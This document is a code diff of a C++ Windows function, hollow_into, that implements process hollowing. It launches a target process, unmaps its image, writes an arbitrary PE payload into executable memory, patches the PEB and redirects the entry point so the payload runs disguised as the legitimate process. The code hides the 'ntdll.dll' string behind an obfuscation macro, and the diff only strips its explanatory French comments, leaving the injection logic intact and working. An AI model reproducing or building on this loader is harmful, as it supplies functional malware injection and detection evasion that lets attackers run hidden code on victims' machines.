@@ -23,14 +23,12 @@ bool hollow_into(const std::string& target, const std::vector<uint8_t>& payload)
     CONTEXT ctx{}; ctx.ContextFlags = CONTEXT_FULL;
     GetThreadContext(pi.hThread, &ctx);
 
-    // ImageBase depuis PEB (x64: RDX+0x10)
     ULONG_PTR img_base_addr = ctx.Rdx + 0x10;
     ULONG_PTR img_base = 0;
     ReadProcessMemory(pi.hProcess,
                       reinterpret_cast<LPCVOID>(img_base_addr),
                       &img_base, sizeof(img_base), nullptr);
 
-    // Unmap l'image originale
     typedef NTSTATUS(WINAPI* NtUnmap_t)(HANDLE, PVOID);
     auto NtUnmap = reinterpret_cast<NtUnmap_t>(
         GetProcAddress(LoadLibraryA(XS("ntdll.dll").c_str()),
@@ -41,13 +39,11 @@ bool hollow_into(const std::string& target, const std::vector<uint8_t>& payload)
     auto* nt  = reinterpret_cast<const IMAGE_NT_HEADERS*>(
         payload.data() + dos->e_lfanew);
 
-    // Alloue à l'ImageBase souhaitée
     LPVOID remote = VirtualAllocEx(
         pi.hProcess,
         reinterpret_cast<LPVOID>(nt->OptionalHeader.ImageBase),
         nt->OptionalHeader.SizeOfImage,
         MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-
     if (!remote)
         remote = VirtualAllocEx(pi.hProcess, nullptr,
                                 nt->OptionalHeader.SizeOfImage,
@@ -55,12 +51,10 @@ bool hollow_into(const std::string& target, const std::vector<uint8_t>& payload)
                                 PAGE_EXECUTE_READWRITE);
     if (!remote) { TerminateProcess(pi.hProcess, 0); return false; }
 
-    // Headers
     WriteProcessMemory(pi.hProcess, remote,
                        payload.data(),
                        nt->OptionalHeader.SizeOfHeaders, nullptr);
 
-    // Sections
     auto* sec = IMAGE_FIRST_SECTION(nt);
     for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, sec++) {
         if (!sec->SizeOfRawData) continue;
@@ -70,18 +64,15 @@ bool hollow_into(const std::string& target, const std::vector<uint8_t>& payload)
             sec->SizeOfRawData, nullptr);
     }
 
-    // Update ImageBase dans PEB
     WriteProcessMemory(pi.hProcess,
                        reinterpret_cast<LPVOID>(img_base_addr),
                        &remote, sizeof(remote), nullptr);
 
-    // Redirige entrypoint
     ULONG_PTR ep = reinterpret_cast<ULONG_PTR>(remote)
                  + nt->OptionalHeader.AddressOfEntryPoint;
     ctx.Rcx = ep;
     SetThreadContext(pi.hThread, &ctx);
     ResumeThread(pi.hThread);
-
     CloseHandle(pi.hThread);
     CloseHandle(pi.hProcess);
     return true;
